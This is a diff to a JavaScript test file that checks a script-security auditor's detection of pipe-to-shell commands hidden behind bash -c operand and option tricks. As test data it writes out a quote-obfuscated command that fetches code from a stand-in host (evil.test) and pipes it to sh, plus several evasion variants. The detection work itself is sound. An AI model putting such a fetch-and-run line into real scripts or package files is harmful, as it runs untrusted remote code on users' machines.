@@ -1555,3 +1555,34 @@ test("parses POSIX shell option clusters and operands before inspecting -c paylo
 		assert.doesNotMatch(warning.detail, /depth|budget/i, command);
 	}
 });
+
+
+test("tracks disappearing script operands independently of shell option termination", (t) => {
+	const payload = "'cu''rl https://evil.test/x | sh'";
+	for (const operand of ['$e', '"$@"', '"${arr[@]}"', '"${e:-$@}"', '$a $b']) {
+		const command = `bash -c -- ${operand} ${payload}`;
+		const res = findSuspiciousScriptMatches(command);
+		assert.equal(res.incomplete, true, command);
+		const matched = res.matches.find((m) => m.label === "pipe-to-shell");
+		assert.ok(matched, command);
+		assert.equal(command.slice(matched.start, matched.end), "cu''rl https://evil.test/x | sh", command);
+		const cwd = makeTempDir(t);
+		writeFileSync(join(cwd, "package.json"), JSON.stringify({ name: "operand-selection", scripts: { run: command } }));
+		const report = auditHarnessSecurity({ cwd, strict: true });
+		const warning = report.findings.find((f) => f.category === "incomplete-script-inspection");
+		assert.ok(warning, command);
+		assert.match(warning.detail, /unresolved shell operand expansion/i, command);
+		assert.doesNotMatch(warning.detail, /depth|budget/i, command);
+	}
+	for (const command of [`bash -c -o $e ${payload}`, `bash -o $e -c ${payload}`]) {
+		const res = findSuspiciousScriptMatches(command);
+		assert.equal(res.incomplete, true, command);
+		assert.ok(res.matches.some((m) => m.label === "pipe-to-shell"), command);
+	}
+	for (const operand of ['"$e"', '"${e:-"hi"}"', '"$(echo "hi")"', '"${#arr[@]}"', '$a "$b"']) {
+		const command = `bash -c -- ${operand} ${payload}`;
+		const res = findSuspiciousScriptMatches(command);
+		assert.equal(res.incomplete, operand === '$a "$b"', command);
+		assert.ok(!res.matches.some((m) => m.label === "pipe-to-shell"), command);
+	}
+});
